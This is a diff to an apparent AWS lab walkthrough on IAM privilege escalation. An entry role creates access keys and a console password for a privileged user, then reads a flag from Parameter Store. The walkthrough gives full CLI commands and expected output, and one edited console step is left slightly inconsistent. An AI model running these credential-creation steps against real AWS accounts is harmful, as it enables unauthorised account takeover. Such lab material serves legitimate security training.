@@ -27,7 +27,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-createcredentials-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-createcredentials-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -50,7 +50,7 @@ Expected output:
 {
   "UserId": "AROA...:lab-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-createcredentials-entry/lab-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-createcredentials-entry/lab-session"
 }
 ```
 
@@ -71,7 +71,7 @@ echo "Current role: $ROLE_NAME"
 aws iam list-role-policies --role-name $ROLE_NAME | jq
 
 # Get the policy document
-aws iam get-role-policy --role-name $ROLE_NAME --policy-name specter-lab-createcredentials-entry-policy | jq
+aws iam get-role-policy --role-name $ROLE_NAME --policy-name aws-lab-createcredentials-entry-policy | jq
 ```
 
 You should see you have:
@@ -91,13 +91,13 @@ aws iam list-users --query 'Users[*].[UserName,Arn]' --output table | jq
 
 Look for the privileged target user:
 ```
-specter-lab-createcredentials-privileged
+aws-lab-createcredentials-privileged
 ```
 
 Get details about the target user:
 
 ```bash
-TARGET_USER="specter-lab-createcredentials-privileged"
+TARGET_USER="aws-lab-createcredentials-privileged"
 
 aws iam get-user --user-name $TARGET_USER | jq
 ```
@@ -141,10 +141,10 @@ List policies attached to the target user:
 aws iam list-user-policies --user-name $TARGET_USER | jq
 
 # Get inline policy details
-aws iam get-user-policy --user-name $TARGET_USER --policy-name specter-lab-createcredentials-privileged-policy | jq
+aws iam get-user-policy --user-name $TARGET_USER --policy-name aws-lab-createcredentials-privileged-policy | jq
 ```
 
-The target user has permissions to read the flag from the IAM role, but we can't use them directly because the user has no active credentials.
+The target user has permissions to read the flag from Parameter Store, but we can't use them directly because the user has no active credentials.
 
 ## Exploitation
 
@@ -162,7 +162,7 @@ Expected output:
 ```json
 {
   "AccessKey": {
-    "UserName": "specter-lab-createcredentials-privileged",
+    "UserName": "aws-lab-createcredentials-privileged",
     "AccessKeyId": "AKIA...",
     "Status": "Active",
     "SecretAccessKey": "wJalrXUtnFEMI/K7MDENG...",
@@ -195,7 +195,7 @@ Expected output:
 {
   "UserId": "AIDA...",
   "Account": "123456789012",
-  "Arn": "arn:aws:iam::123456789012:user/specter-lab-createcredentials-privileged"
+  "Arn": "arn:aws:iam::123456789012:user/aws-lab-createcredentials-privileged"
 }
 ```
 
@@ -206,7 +206,7 @@ Expected output:
 Now with the privileged user's credentials, retrieve the flag:
 
 ```bash
-aws iam get-role --role-name specter-lab-createcredentials-flag-holder --query 'Role.Tags[?Key==`flag`].Value' | jq
+aws ssm get-parameter --name /aws-labs/aws-lab/createcredentials/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
@@ -232,7 +232,7 @@ Expected output:
 ```json
 {
   "LoginProfile": {
-    "UserName": "specter-lab-createcredentials-privileged",
+    "UserName": "aws-lab-createcredentials-privileged",
     "CreateDate": "2024-01-15T12:45:00Z",
     "PasswordResetRequired": false
   }
@@ -265,7 +265,7 @@ https://console.aws.amazon.com/
 2. Enter the Account ID: `<your-account-id>`
 3. Click "Next"
 4. Sign in as IAM user:
-   - **Username**: `specter-lab-createcredentials-privileged`
+   - **Username**: `aws-lab-createcredentials-privileged`
    - **Password**: `MySecurePassword123!`
 5. Click "Sign in"
 
@@ -275,10 +275,10 @@ Once logged in:
 
 1. Navigate to **IAM** service
 2. Click on **Roles** in the left sidebar
-3. Find and click on the role: `specter-lab-flag-holder`
-4. Click on the **Tags** tab
-5. Find the tag with Key: `flag`
-6. Read the flag value!
+3. Open **Parameter Store**
+4. Find the parameter `/aws-labs/aws-lab/createcredentials/flag`
+5. Choose **Show decrypted value**
+6. Read the flag value
 
 ## Understanding the Attack
 
@@ -303,7 +303,7 @@ New Access Keys Created
     |
 Acting as Privileged User
     |
-    | iam:GetRole on flag holder
+    | ssm:GetParameter on lab flag
     |
 Flag Retrieved!
 ```
@@ -335,4 +335,3 @@ Flag Retrieved!
 - [Managing Access Keys](https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_access-keys.html)
 - [Managing Console Passwords](https://docs.aws.amazon.com/IAM/latest/UserGuide/id_credentials_passwords_admin-change-user.html)
 - [Rhino Security Labs: AWS Privilege Escalation Methods](https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation/)
-
